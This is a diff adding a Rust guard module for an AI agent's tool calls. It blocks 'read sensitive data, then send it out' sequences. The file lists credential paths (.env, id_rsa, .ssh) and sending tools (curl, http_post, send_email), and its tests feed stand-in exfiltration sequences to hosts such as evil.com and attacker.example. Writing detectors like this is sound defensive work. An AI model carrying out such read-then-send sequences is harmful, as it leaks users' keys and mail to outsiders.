@@ -1,0 +1,95 @@
+//! 跨工具数据流规则（借鉴 invariant）：检测「先读敏感数据 -> 再外发」这类跨调用的危险序列。
+//!
+//! 单步判定看不住"组合攻击"（读 .env 无害、发邮件无害，但先读后外发就是数据外泄）。
+//! 本模块对一**串**工具调用做流式匹配。
+
+#[derive(Debug, Clone)]
+pub struct Step {
+    /// 工具/动作名：read / cat / get_inbox / send_email / http_post / upload / curl ...
+    pub tool: String,
+    /// 细节：路径 / 目标地址等。
+    pub detail: String,
+}
+
+impl Step {
+    pub fn parse(s: &str) -> Step {
+        // 形如 "read:.env" / "send_email:evil.com"
+        let (tool, detail) = s.split_once(':').unwrap_or((s, ""));
+        Step { tool: tool.trim().to_string(), detail: detail.trim().to_string() }
+    }
+}
+
+#[derive(Debug, Clone, PartialEq, Eq)]
+pub enum FlowVerdict {
+    Allow,
+    Block(String),
+}
+
+/// 检测数据外泄流：出现敏感读取后，任何后续外发动作 -> BLOCK。
+pub fn check(seq: &[Step]) -> FlowVerdict {
+    let mut saw_secret_read = false;
+    for s in seq {
+        let t = s.tool.to_lowercase();
+        let d = s.detail.to_lowercase();
+
+        let is_read = matches!(t.as_str(), "read" | "cat" | "read_file" | "get" | "get_inbox" | "download");
+        let tool_sensitive = t.contains("inbox")
+            || t.contains("keychain")
+            || t.contains("secret")
+            || t.contains("password");
+        let detail_sensitive = d.contains(".env")
+            || d.contains("id_rsa")
+            || d.contains("id_ed25519")
+            || d.contains(".ssh")
+            || d.contains("credentials")
+            || d.contains("secret")
+            || d.contains("inbox")
+            || d.contains("password");
+        if is_read && (tool_sensitive || detail_sensitive) {
+            saw_secret_read = true;
+        }
+
+        let is_send = matches!(t.as_str(), "send_email" | "send" | "http_post" | "post" | "upload" | "curl" | "fetch" | "webhook")
+            || t.contains("send");
+        if saw_secret_read && is_send {
+            return FlowVerdict::Block(format!(
+                "数据外泄：读取敏感数据后，经「{}」向「{}」外发",
+                s.tool, s.detail
+            ));
+        }
+    }
+    FlowVerdict::Allow
+}
+
+#[cfg(test)]
+mod tests {
+    use super::*;
+
+    fn seq(items: &[&str]) -> Vec<Step> {
+        items.iter().map(|s| Step::parse(s)).collect()
+    }
+
+    #[test]
+    fn read_secret_then_send_blocks() {
+        let v = check(&seq(&["read:.env", "send_email:evil.com"]));
+        assert!(matches!(v, FlowVerdict::Block(_)));
+    }
+
+    #[test]
+    fn inbox_then_external_send_blocks() {
+        let v = check(&seq(&["get_inbox:user", "http_post:attacker.example"]));
+        assert!(matches!(v, FlowVerdict::Block(_)));
+    }
+
+    #[test]
+    fn plain_read_then_send_allows() {
+        let v = check(&seq(&["read:notes.txt", "send_email:ok"]));
+        assert_eq!(v, FlowVerdict::Allow);
+    }
+
+    #[test]
+    fn send_without_secret_allows() {
+        let v = check(&seq(&["read:.env"])); // 只读没外发
+        assert_eq!(v, FlowVerdict::Allow);
+    }
+}
